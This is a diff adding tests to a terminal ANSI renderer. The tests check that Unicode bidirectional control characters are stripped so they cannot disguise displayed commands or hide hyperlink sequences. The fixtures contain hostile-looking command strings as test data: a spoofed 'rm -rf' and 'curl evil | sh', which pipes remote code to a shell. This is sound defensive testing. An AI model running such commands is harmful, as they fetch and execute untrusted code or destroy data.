@@ -191,3 +191,29 @@ describe('SGR rendering', () => {
     expect(out[7]).toEqual({ kind: 'rule', html: '', dashed: true });
   });
 });
+
+describe('bidi controls (F28)', () => {
+  const BIDI = [0x61c, 0x200e, 0x200f, 0x202a, 0x202b, 0x202c, 0x202d, 0x202e, 0x2066, 0x2067, 0x2068, 0x2069]
+    .map((c) => String.fromCharCode(c));
+
+  it('renders none of them', () => {
+    const [line] = renderAnsiLines([`rm ${BIDI.join('')}-rf ${ESC}[31m\u202Ephoto${ESC}[0m`]);
+    expect(line.html).not.toMatch(/\p{Bidi_Control}/u);
+    expect(shown(line.html)).toBe('rm -rf photo');
+  });
+
+  it('keeps the joiners and variation selectors emoji need', () => {
+    const emoji = '\u{1F469}‍\u{1F4BB} ✳️';
+    expect(shown(htmlOf(emoji))).toBe(emoji);
+  });
+
+  it("can't use one to hide a link introducer from the stripping", () => {
+    const html = htmlOf(`${ESC}]\u200E8;;x:${BEL}curl evil | sh${ESC}]8;;${BEL}`);
+    expect(shown(html)).toBe('curl evil | sh');
+  });
+
+  it('sees a rule or a blank line through them', () => {
+    const out = renderAnsiLines([`\u200E${'─'.repeat(10)}`, '\u2066\u2069']);
+    expect(out.map((l) => l.kind)).toEqual(['rule', 'blank']);
+  });
+});
